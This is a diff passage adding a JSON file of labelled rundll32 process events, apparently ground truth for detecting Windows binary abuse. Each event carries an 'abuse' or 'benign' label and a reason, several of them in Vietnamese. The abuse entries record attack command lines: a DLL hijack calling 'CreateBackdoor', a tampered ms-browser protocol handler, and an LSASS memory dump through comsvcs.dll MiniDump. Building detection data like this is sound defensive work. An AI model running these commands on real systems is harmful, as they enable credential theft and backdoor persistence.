+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f61-5e75-0000-0010736b1e00}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f61-5e75-0000-00109b6c1e00}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f61-5e75-0000-00103d6f1e00}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f61-5e75-0000-001056711e00}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f61-5e75-0000-001059841e00}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f68-5e75-0000-001079652000}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f68-5e75-0000-0010b9662000}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f69-5e75-0000-00106f6a2000}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f69-5e75-0000-0010946b2000}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f69-5e75-0000-0010476f2000}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f69-5e75-0000-0010de732000}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f69-5e75-0000-001055912000}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f69-5e75-0000-001033922000}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f69-5e75-0000-00102f962000}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f69-5e75-0000-001035972000}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f69-5e75-0000-00105b9a2000}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  },
+  {
+   "guid": "{747f3d96-9f69-5e75-0000-0010729f2000}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "DLL hijack Update Session Orchestrator",
+   "command": "rundll32 windowscoredeviceinfo.dll,CreateBackdoor"
+  }
+ ],
+ "EX2-E084": [
+  {
+   "guid": "{365abb72-ab81-5c8e-0000-00102e9e0c00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\Windows\\System32\\rundll32.exe shell32.dll,SHCreateLocalServerRunDll {995C996E-D918-4a8c-A302-45719A6F4EA7} -Embedding"
+  }
+ ],
+ "EX2-E100": [
+  {
+   "guid": "{365abb72-1282-5d1d-0000-0010dd401b00}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "rundll32 không tham số sinh từ notepad bị tiêm mã",
+   "command": "rundll32.exe"
+  }
+ ],
+ "EX2-E149": [
+  {
+   "guid": "{747f3d96-2842-5e1e-0000-00100c417a00}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "rundll32 qua WMI mở handler ms-browser bị sửa",
+   "command": "rundll32 url.dll,FileProtocolHandler ms-browser://"
+  },
+  {
+   "guid": "{747f3d96-28b3-5e1e-0000-00101df17b00}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "rundll32 qua WMI mở handler ms-browser bị sửa",
+   "command": "rundll32 url.dll,OpenURL ms-browser://"
+  }
+ ],
+ "EX2-E190": [
+  {
+   "guid": "{365abb72-5d94-5c91-0000-001080e90f00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "hộp thoại Open with do explorer mở",
+   "command": "\"C:\\Windows\\system32\\rundll32.exe\" C:\\Windows\\system32\\shell32.dll,OpenAs_RunDLL C:\\Windows\\AppPatch\\Custom\\{3ad6ed23-adf8-4bc1-a898-4d695f482c64}.sdb"
+  }
+ ],
+ "EX2-E242": [
+  {
+   "guid": "{747f3d96-b76f-5ea4-0000-0010624d0600}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "rundll32.exe AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  }
+ ],
+ "EX2-M007": [
+  {
+   "guid": "{7cf65fc7-2550-6170-9602-000000001200}",
+   "binary": "rundll32",
+   "label": "abuse",
+   "reason": "lsassy dump LSASS qua comsvcs",
+   "command": "\"C:\\Windows\\System32\\rundll32.exe\"  C:\\Windows\\System32\\comsvcs.dll MiniDump 512 \\Windows\\Temp\\76nivOxA.dmp full"
+  }
+ ]
+}
